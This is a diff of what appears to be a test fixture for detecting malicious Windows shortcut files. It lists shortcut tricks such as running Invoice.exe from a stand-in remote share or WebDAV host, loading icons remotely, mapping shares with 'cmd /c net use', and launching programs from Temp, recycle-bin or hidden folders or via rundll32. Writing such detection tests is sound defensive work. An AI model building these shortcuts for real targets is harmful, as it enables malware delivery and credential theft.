@@ -95,7 +95,6 @@ ATTACK_TRICKS = {
         "block of its own": shortcut(CMD, BESIDE, blocks=struct.pack("<II", 300_008, 0xA00000FF) + b"x" * 300_000),
     },
     "remote": {
-        "program": shortcut("\\\\203.0.113.9\\share\\Invoice.exe"),
         "program on a web server": shortcut("\\\\files.example.net@SSL\\DavWWWRoot\\Invoice.exe"),
         "folder on a web server": shortcut("\\\\203.0.113.9@8080\\docs"),
         "icon": shortcut("C:\\Reports\\a.txt", icon="\\\\203.0.113.9\\s\\a.ico"),
@@ -111,9 +110,34 @@ ATTACK_TRICKS = {
         "folder of a blank": shortcut(CMD, "/c \"" + chr(0xA0) + "\\a.exe\""),
         "folder of the Mac": shortcut(CMD, "/c __MACOSX\\.a\\a.exe"),
         "recycle bin": shortcut(CMD, "/c start $RECYCLE.BIN\\S-1-5-21\\a.exe"),
-        "shared folder": shortcut("C:\\Users\\Public\\a.exe"),
-        "temporary folder": shortcut("C:\\Users\\anna\\AppData\\Local\\Temp\\a.exe"),
+        "script in the shared folder": shortcut("C:\\Users\\Public\\a.bat"),
+        "screen saver in the shared folder": shortcut("C:\\Users\\Public\\a.scr"),
+        "temporary folder by cmd": shortcut(CMD, "/c start %TEMP%\\a.exe"),
         "library by its number": shortcut(SYS + "rundll32.exe", "/s main.dll,#1", folder="%CD%"),
+    },
+}
+
+# Ordinary in a shortcut that was made on this computer, and a trick in one from somebody else.
+ODD_FROM_OUTSIDE = {
+    "odd_place": {
+        "temporary folder": shortcut("C:\\Users\\anna\\AppData\\Local\\Temp\\a.exe"),
+        "temporary folder by its variable": shortcut(info="", variable="%TEMP%\\App\\App.exe"),
+        "package and switches": shortcut("C:\\Windows\\Temp\\setup.msi", "/quiet /norestart"),
+        "shared folder": shortcut("C:\\Users\\Public\\a.exe", relative="..\\..\\Public\\a.exe"),
+        "given to a program": shortcut("C:\\Program Files\\App\\app.exe", "/run C:\\Windows\\Temp\\a.exe"),
+    },
+    "remote": {
+        "program": shortcut("\\\\203.0.113.9\\share\\Invoice.exe"),
+        "package": shortcut("\\\\203.0.113.9\\share\\Invoice.msi", "/quiet"),
+        "program by the longer number": shortcut("\\\\2001-db8--9.ipv6-literal.net\\share\\Invoice.exe"),
+        "program with its icon and folder": shortcut("\\\\203.0.113.9\\share\\a.exe", folder="\\\\203.0.113.9\\share",
+                                                     icon="\\\\203.0.113.9\\share\\a.ico"),
+    },
+    "remote_folder": {
+        "folder": shortcut("\\\\203.0.113.9\\documents"),
+        "document": shortcut("\\\\203.0.113.9\\documents\\a.pdf"),
+        "folder by explorer": shortcut("C:\\Windows\\explorer.exe", "\\\\203.0.113.9\\documents"),
+        "folder as a drive": shortcut(CMD, "/c net use Z: \\\\203.0.113.9\\documents"),
     },
 }
 
